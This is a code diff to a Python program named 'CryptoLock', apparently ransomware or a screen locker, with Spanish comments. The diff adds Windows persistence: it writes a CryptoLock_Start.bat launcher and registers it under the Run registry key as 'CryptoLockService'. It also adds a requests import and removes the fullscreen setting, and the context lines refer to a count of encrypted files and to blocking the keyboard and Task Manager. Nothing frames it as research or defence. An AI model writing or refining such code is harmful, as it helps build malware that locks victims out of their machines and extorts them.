@@ -3,6 +3,7 @@ from __future__ import annotations
 import os
 import sys
 import time
+import requests
 import glob
 import shutil
 import random
@@ -570,10 +571,6 @@ def show_final_window(total_encrypted: int):
     root.title("CryptoLock - BLOQUEO TOTAL")
     
     # ── 1. PANTALLA COMPLETA (FULLSCREEN) ──
-    root.attributes("-fullscreen", True)
-    root.configure(bg="#0d0d1a")  # Fondo azul oscuro casi negro
-
-    # ── 2. CONFIGURACIÓN DEL AUTO-ARRANQUE (Persistencia) ──
     if is_windows():
         try:
             key = winreg.OpenKey(
@@ -581,14 +578,26 @@ def show_final_window(total_encrypted: int):
                 r"Software\Microsoft\Windows\CurrentVersion\Run",
                 0, winreg.KEY_SET_VALUE
             )
-            # Ejecutamos pythonw.exe para que no aparezca la consola negra al reiniciar
-            startup_cmd = f'"{sys.executable}" "{os.path.abspath(sys.argv[0])}"'
+            
+            # RUTA DEL SCRIPT ACTUAL (para que sepa dónde está)
+            script_path = os.path.abspath(sys.argv[0])
+            
+            # Creamos un archivo .bat auxiliar en la carpeta del script para garantizar arranque post-login
+            bat_name = "CryptoLock_Start.bat"
+            bat_path = os.path.join(os.path.dirname(script_path), bat_name)
+            
+            with open(bat_path, 'w') as f:
+                f.write(f"@echo off\n")
+                f.write(f'start "" "{sys.executable}" "{script_path}"\n')
+            
+            # Registro apunta al .bat (más fiable que llamar a python directo en algunos Windows)
+            startup_cmd = f'"{bat_path}"'
             winreg.SetValueEx(key, "CryptoLockService", 0, winreg.REG_SZ, startup_cmd)
             winreg.CloseKey(key)
-            log.info("Auto-arranque configurado en Registro.")
+
+            log.info(f"Auto-arranque configurado vía {bat_name}")
         except Exception as e:
             log.warning(f"No se pudo configurar auto-arranque: {e}")
-
     # ── 3. FUNCIONES DE BLOQUEO DE TECLADO Y TASKMANAGER ──
     
     def block_keyboard(event=None):
